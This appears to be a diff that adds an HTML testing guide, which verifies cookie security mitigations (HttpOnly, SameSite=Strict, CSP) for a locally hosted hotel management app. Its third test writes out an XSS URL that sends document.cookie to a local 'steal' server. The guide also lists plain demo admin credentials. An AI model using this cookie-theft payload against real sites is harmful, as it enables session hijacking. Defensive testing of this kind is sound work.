@@ -1,0 +1,221 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Cookie Security Mitigation Tests</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            padding: 20px;
+            max-width: 900px;
+            margin: 0 auto;
+            line-height: 1.6;
+        }
+        .test-section {
+            background: #f8f9fa;
+            border: 1px solid #dee2e6;
+            padding: 20px;
+            margin: 20px 0;
+            border-radius: 5px;
+        }
+        .success {
+            color: #28a745;
+            font-weight: bold;
+        }
+        .warning {
+            color: #ffc107;
+            font-weight: bold;
+        }
+        .error {
+            color: #dc3545;
+            font-weight: bold;
+        }
+        code {
+            background: #f4f4f4;
+            padding: 2px 6px;
+            border-radius: 3px;
+            font-family: 'Courier New', monospace;
+        }
+        pre {
+            background: #f4f4f4;
+            padding: 10px;
+            border-radius: 5px;
+            overflow-x: auto;
+        }
+        .step {
+            margin: 10px 0;
+            padding-left: 20px;
+        }
+        h1 {
+            color: #333;
+        }
+        h2 {
+            color: #555;
+            border-bottom: 2px solid #007bff;
+            padding-bottom: 5px;
+        }
+    </style>
+</head>
+<body>
+    <h1>🍪 Cookie Security Mitigation Testing Guide</h1>
+    
+    <div class="test-section">
+        <h2>Test 1: Verify Cookie Attributes</h2>
+        <p><strong>Objective:</strong> Verify that PHPSESSID cookie has HttpOnly, Secure, and SameSite attributes set.</p>
+        
+        <h3>Steps:</h3>
+        <div class="step">
+            <strong>Step 1:</strong> Login to the system<br>
+            <code>http://localhost:8080/Hotel-Management-System/index.php</code><br>
+            Staff Login: <code>Admin@gmail.com</code> / <code>1234</code>
+        </div>
+        
+        <div class="step">
+            <strong>Step 2:</strong> Open Browser DevTools (F12)
+        </div>
+        
+        <div class="step">
+            <strong>Step 3:</strong> Go to <strong>Application</strong> tab (Chrome) or <strong>Storage</strong> tab (Firefox)
+        </div>
+        
+        <div class="step">
+            <strong>Step 4:</strong> Click on <strong>Cookies</strong> → <code>http://localhost:8080</code>
+        </div>
+        
+        <div class="step">
+            <strong>Step 5:</strong> Find the <code>PHPSESSID</code> cookie and check its attributes:
+            <ul>
+                <li><strong>HttpOnly:</strong> Should be <span class="success">✓ checked</span></li>
+                <li><strong>Secure:</strong> Should be <span class="warning">false</span> (for HTTP localhost) or <span class="success">true</span> (for HTTPS)</li>
+                <li><strong>SameSite:</strong> Should be <span class="success">Strict</span></li>
+            </ul>
+        </div>
+        
+        <div class="step">
+            <strong>Step 6:</strong> Also verify in Network tab:
+            <ul>
+                <li>Open <strong>Network</strong> tab</li>
+                <li>Refresh the page (F5)</li>
+                <li>Click on any request</li>
+                <li>Go to <strong>Headers</strong> → <strong>Response Headers</strong></li>
+                <li>Look for: <code>Set-Cookie: PHPSESSID=...; HttpOnly; SameSite=Strict</code></li>
+            </ul>
+        </div>
+        
+        <p><strong>Expected Result:</strong> <span class="success">All cookie attributes set correctly ✓</span></p>
+    </div>
+    
+    <div class="test-section">
+        <h2>Test 2: JavaScript Cookie Access (Should Fail)</h2>
+        <p><strong>Objective:</strong> Verify that JavaScript cannot access the session cookie due to HttpOnly flag.</p>
+        
+        <h3>Steps:</h3>
+        <div class="step">
+            <strong>Step 1:</strong> Make sure you're logged in to the system
+        </div>
+        
+        <div class="step">
+            <strong>Step 2:</strong> Open Browser Console (F12 → Console tab)
+        </div>
+        
+        <div class="step">
+            <strong>Step 3:</strong> Type and run this command:
+            <pre>console.log(document.cookie);</pre>
+        </div>
+        
+        <div class="step">
+            <strong>Step 4:</strong> Check the output
+        </div>
+        
+        <h3>Before Mitigation:</h3>
+        <pre>// Result: "PHPSESSID=abc123..." (accessible!)</pre>
+        
+        <h3>After Mitigation:</h3>
+        <pre>// Result: "" (empty - protected!)</pre>
+        
+        <p><strong>Expected Result:</strong> <span class="success">Empty string (cookie protected by HttpOnly) ✓</span></p>
+        
+        <p><strong>Why it works:</strong> The <code>HttpOnly</code> flag prevents JavaScript from accessing the cookie via <code>document.cookie</code>.</p>
+    </div>
+    
+    <div class="test-section">
+        <h2>Test 3: Replay Cookie Theft XSS (Should Fail)</h2>
+        <p><strong>Objective:</strong> Verify that XSS attacks cannot steal the session cookie.</p>
+        
+        <h3>Steps:</h3>
+        <div class="step">
+            <strong>Step 1:</strong> Start the attacker server (optional, for demonstration):
+            <pre>python3 steal_server.py</pre>
+            Keep this terminal window open.
+        </div>
+        
+        <div class="step">
+            <strong>Step 2:</strong> Make sure you're logged in to the admin panel
+        </div>
+        
+        <div class="step">
+            <strong>Step 3:</strong> Open a new tab in the same browser (keep admin session active)
+        </div>
+        
+        <div class="step">
+            <strong>Step 4:</strong> Visit this XSS attack URL:
+            <pre>http://localhost:8080/Hotel-Management-System/admin/room_booking.php?search=%3Cscript%3Efetch('http://127.0.0.1:8000/steal?c='%20%2B%20document.cookie)%3B%3C/script%3E</pre>
+            Or click this link: <a href="http://localhost:8080/Hotel-Management-System/admin/room_booking.php?search=%3Cscript%3Efetch('http://127.0.0.1:8000/steal?c='%20%2B%20document.cookie)%3B%3C/script%3E" target="_blank">Test XSS Cookie Theft</a>
+        </div>
+        
+        <div class="step">
+            <strong>Step 5:</strong> Check the attacker server terminal (if running):
+            <ul>
+                <li>You should see: <code>[STOLEN COOKIE] </code> (empty or nothing)</li>
+            </ul>
+        </div>
+        
+        <div class="step">
+            <strong>Step 6:</strong> Check browser console (F12):
+            <ul>
+                <li>You may see CSP violation (CSP blocks external fetch)</li>
+                <li>Even if script runs, <code>document.cookie</code> returns empty string</li>
+            </ul>
+        </div>
+        
+        <h3>Before Mitigation:</h3>
+        <pre>Attacker server received: "PHPSESSID=abc123..."</pre>
+        
+        <h3>After Mitigation:</h3>
+        <pre>Attacker server received: "" (empty string - no cookie!)</pre>
+        
+        <p><strong>Expected Result:</strong> <span class="success">Attacker server received: Empty string (no cookie stolen) ✓</span></p>
+        
+        <p><strong>Why it works:</strong> 
+        <ul>
+            <li><code>HttpOnly</code> flag prevents JavaScript from accessing the cookie</li>
+            <li><code>SameSite=Strict</code> prevents cookie from being sent in cross-site requests</li>
+            <li>CSP (Content Security Policy) may also block external fetch requests</li>
+        </ul>
+        </p>
+    </div>
+    
+    <div class="test-section">
+        <h2>Quick Test Script</h2>
+        <p>Run this in your browser console while logged in:</p>
+        <pre>
+// Test cookie access
+console.log("Cookie access test:");
+console.log("document.cookie =", document.cookie);
+console.log("Expected: Empty string (protected by HttpOnly)");
+        </pre>
+    </div>
+    
+    <div class="test-section">
+        <h2>Summary Checklist</h2>
+        <ul>
+            <li>✓ Cookie has <strong>HttpOnly</strong> flag set</li>
+            <li>✓ Cookie has <strong>SameSite=Strict</strong> set</li>
+            <li>✓ JavaScript cannot access cookie (<code>document.cookie</code> returns empty)</li>
+            <li>✓ XSS attacks cannot steal cookie</li>
+            <li>✓ Cookie theft attempts fail</li>
+        </ul>
+    </div>
+</body>
+</html>
+
